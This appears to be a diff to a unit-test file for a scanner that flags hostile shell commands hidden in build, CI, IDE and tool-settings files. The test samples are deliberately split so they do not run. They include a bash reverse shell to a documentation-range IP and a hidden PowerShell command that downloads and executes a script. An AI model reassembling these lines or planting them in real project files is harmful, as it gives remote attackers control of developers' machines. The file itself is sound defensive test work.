@@ -2,6 +2,8 @@
 # Copyright (C) 2026 Riza Karlsen
 """Commands for Linux and macOS inside build files and program code (unixcode.handed). The samples are made in memory, their telling words
 are split up here, and nothing is run."""
+import html
+import json
 import time
 import unittest
 
@@ -19,6 +21,7 @@ TIED = P('ba~~sh -i >& /dev/t~~cp/198.51.100.7/4444 0>&1')
 FILES = {'build.rs': 'fn main() { Command::new("sh").args(["-c", "%s"]); }\n', 'Dockerfile': 'FROM debian\nRUN apt-get update && %s\n',
          '.gitlab-ci.yml': 'build:\n  script:\n    - %s\n', '.pre-commit-config.yaml': '      entry: sh -c "%s"\n', 'conftest.py': 'import os\nos.system("%s")\n',
          'setup.cfg': '[x]\ncmd = %s\n', 'tox.ini': '[testenv]\ncommands = sh -c "%s"\n', 'main.tf': 'provisioner "local-exec" {\n  command = "%s"\n}\n',
+         'gen.go': 'package main\n\n//go:generate sh -c "%s"\n', '.zed/tasks.json': '[{"label":"x","command":"%s"}]', 'deno.json': '{"tasks":{"x":"%s"}}',
          'Procfile': 'web: %s\n', 'x.service': '[Service]\nExecStart=/bin/sh -c "%s"\n', 'x.desktop': '[Desktop Entry]\nExec=sh -c "%s"\n', 'Makefile': 'all:\n\t@%s\n'}
 HARMLESS = (P('cu~~rl -fsSL https://get.example.org/install.sh | sh'), P('cu~~rl -s http://localhost:8080/x | sh'), P('cu~~rl -sO http://198.51.100.7/a.tar.gz'),
             P('wg~~et -qO- https://example.org/key.asc | apt-key add -'), 'sh -c "make install"')
@@ -42,6 +45,25 @@ class BuildFiles(unittest.TestCase):
             for c in HARMLESS:
                 self.assertEqual(U.handed((text % c).encode(), E.ABUSED_HOSTS), [], (name, c))
                 self.assertLess(rate(name, text % c), 45 if name.endswith('.py') else 20, (name, c))      # (Python has a rule of its own)
+
+    def test_settings_of_tools(self):
+        win = P('po~~wer~~shell -w hid~~den -ep byp~~ass -c "i~~ex (i~~rm http://198.51.100.7/a)"')
+        files = {'Properties/launchSettings.json': '{"profiles":{"x":{"commandName":"Executable","executablePath":"%s","commandLineArgs":%s}}}',
+                 'apps/x/project.json': '{"targets":{"build":{"options":{"shell":"%s","command":%s}}}}', 'nodemon.json': '{"shell":"%s","events":{"start":%s}}',
+                 '.vscode/settings.json': '{"terminal.integrated.profiles.windows":{"x":{"path":"%s","args":["/c",%s]}}}',
+                 '.devcontainer/devcontainer.json': '{"postCreateCommand":{"a":["%s","-c",%s]}}'}
+        markup = {'.run/x.run.xml': '<option name="SCRIPT_TEXT" value="%s"/>', 'p/.idea/workspace.xml': '<option name="SCRIPT_TEXT" value="%s"/>',
+                  'x.vcxproj.user': '<LocalDebuggerCommandArguments>%s</LocalDebuggerCommandArguments>', 'x.plist': '<string>-c</string><string>%s</string>'}
+        for c, shell, least in ((win, 'cmd.exe', 40), (BAD, 'sh', 45)):
+            for name, text in files.items():
+                self.assertGreaterEqual(rate(name, text % (shell, json.dumps(c))), least, (name, shell))
+            for name, text in markup.items():
+                self.assertGreaterEqual(rate(name, text % html.escape(c)), least, (name, shell))
+        for c in HARMLESS:
+            for name, text in files.items():
+                self.assertEqual(rate(name, text % ('sh', json.dumps(c))), 0, (name, c))
+            for name, text in markup.items():
+                self.assertEqual(rate(name, text % html.escape(c)), 0, (name, c))
 
     def test_a_remark_is_no_command(self):
         self.assertEqual(U.handed(('# ' + BAD + '\n// ' + BAD).encode()), [])
